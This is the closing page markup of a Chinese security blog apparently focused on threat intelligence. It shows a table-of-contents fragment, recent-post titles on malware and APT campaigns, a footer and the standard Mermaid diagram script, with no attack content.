href="#7-3-%E7%BD%91%E7%BB%9C%E5%B1%82%EF%BC%88%E8%A6%81%E7%95%99%E5%AE%8C%E6%95%B4-URL%EF%BC%89"><span class="toc-number">1.8.3.</span> <span class="toc-text">7.3 网络层（要留完整 URL）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#7-4-%E8%A1%8C%E4%B8%BA%E5%B1%82%EF%BC%88%E6%9C%80%E6%8C%81%E4%B9%85%EF%BC%8C%E4%B9%9F%E6%9C%80%E5%80%BC%E5%BE%97%E6%8A%95%E5%85%A5%EF%BC%89"><span class="toc-number">1.8.4.</span> <span class="toc-text">7.4 行为层（最持久，也最值得投入）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#7-5-%E6%9E%B6%E6%9E%84%E5%B1%82%EF%BC%88%E6%B2%BB%E6%9C%AC%EF%BC%89"><span class="toc-number">1.8.5.</span> <span class="toc-text">7.5 架构层（治本）</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%85%AB%E3%80%81%E5%AD%A6%E5%88%B0%E7%9A%84%E5%87%A0%E4%BB%B6%E4%BA%8B"><span class="toc-number">1.9.</span> <span class="toc-text">八、学到的几件事</span></a></li></ol></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/28/KissLoader%E3%80%81Kimsuky%E3%80%81UTA0388/" title="KissLoader、Kimsuky、UTA0388">KissLoader、Kimsuky、UTA0388</a><time datetime="2026-11-28T11:03:06.000Z" title="发表于 2026-11-28 19:03:06">2026-11-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/23/%E5%88%9D%E8%AF%86%E6%B5%8F%E8%A7%88%E5%99%A8%E6%89%A9%E5%B1%95%E6%94%BB%E5%87%BB-%E7%AA%83%E5%8F%96%E5%8A%A0%E5%AF%86%E4%BA%A4%E6%98%93%E8%80%85%E4%BC%9A%E8%AF%9D/" title="初识浏览器扩展攻击:窃取加密交易者的会话与钱包数据">初识浏览器扩展攻击:窃取加密交易者的会话与钱包数据</a><time datetime="2026-11-23T12:38:00.000Z" title="发表于 2026-11-23 20:38:00">2026-11-23</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/06/%E5%88%9D%E8%AF%86APT-SideWinder%E3%80%81%E6%B5%B7%E8%8E%B2%E8%8A%B1%E3%80%81APT36/" title="初识APT:SideWinder、海莲花、APT36">初识APT:SideWinder、海莲花、APT36</a><time datetime="2026-11-06T10:33:47.000Z" title="发表于 2026-11-06 18:33:47">2026-11-06</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/10/31/ClickFix%E6%94%BB%E5%87%BB%E6%B4%BB%E5%8A%A8%E5%AD%A6%E4%B9%A0/" title="ClickFix攻击活动学习">ClickFix攻击活动学习</a><time datetime="2026-10-31T07:45:38.000Z" title="发表于 2026-10-31 15:45:38">2026-10-31</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/10/29/%E5%88%9D%E5%AD%A6%E6%A0%B7%E6%9C%AC%E7%9A%84%E5%8C%85%E8%A3%85%E3%80%81%E5%8A%A0%E8%BD%BD%E4%B8%8E%E8%90%BD%E5%9C%B0/" title="从 NeedyMantis 中初学样本的包装、加载与落地">从 NeedyMantis 中初学样本的包装、加载与落地</a><time datetime="2026-10-29T07:34:03.000Z" title="发表于 2026-10-29 15:34:03">2026-10-29</time></div></div></div></div></div></div></main><footer id="footer" style="background-image: url(/img/preview.jpg);"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2025 - 2026 By 半枫</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 7.3.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.4.3</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js"></script><script src="/js/main.js"></script><div class="js-pjax"><script>(() => {
+  const runMermaid = ele => {
+    window.loadMermaid = true
+    const theme = document.documentElement.getAttribute('data-theme') === 'dark' ? 'dark' : 'default'
+
+    ele.forEach((item, index) => {
+      const mermaidSrc = item.firstElementChild
+      const mermaidThemeConfig = `%%{init:{ 'theme':'${theme}'}}%%\n`
+      const mermaidID = `mermaid-${index}`
+      const mermaidDefinition = mermaidThemeConfig + mermaidSrc.textContent
+
+      const renderFn = mermaid.render(mermaidID, mermaidDefinition)
+      const renderMermaid = svg => {
+        mermaidSrc.insertAdjacentHTML('afterend', svg)
+      }
+
+      // mermaid v9 and v10 compatibility
+      typeof renderFn === 'string' ? renderMermaid(renderFn) : renderFn.then(({ svg }) => renderMermaid(svg))
+    })
+  }
+
+  const codeToMermaid = () => {
+    const codeMermaidEle = document.querySelectorAll('pre > code.mermaid')
+    if (codeMermaidEle.length === 0) return
+
+    codeMermaidEle.forEach(ele => {
+      const preEle = document.createElement('pre')
+      preEle.className = 'mermaid-src'
+      preEle.hidden = true
+      preEle.textContent = ele.textContent
+      const newEle = document.createElement('div')
+      newEle.className = 'mermaid-wrap'
+      newEle.appendChild(preEle)
+      ele.parentNode.replaceWith(newEle)
+    })
+  }
+
+  const loadMermaid = () => {
+    if (true) codeToMermaid()
+    const $mermaid = document.querySelectorAll('#article-container .mermaid-wrap')
+    if ($mermaid.length === 0) return
+
+    const runMermaidFn = () => runMermaid($mermaid)
+    btf.addGlobalFn('themeChange', runMermaidFn, 'mermaid')
+    window.loadMermaid ? runMermaidFn() : btf.getScript('https://registry.npmmirror.com/mermaid/11.9.0/files/dist/mermaid.min.js').then(runMermaidFn)
+  }
+
+  btf.addGlobalFn('encrypt', loadMermaid, 'mermaid')
+  window.pjax ? loadMermaid() : document.addEventListener('DOMContentLoaded', loadMermaid)
+})()</script></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
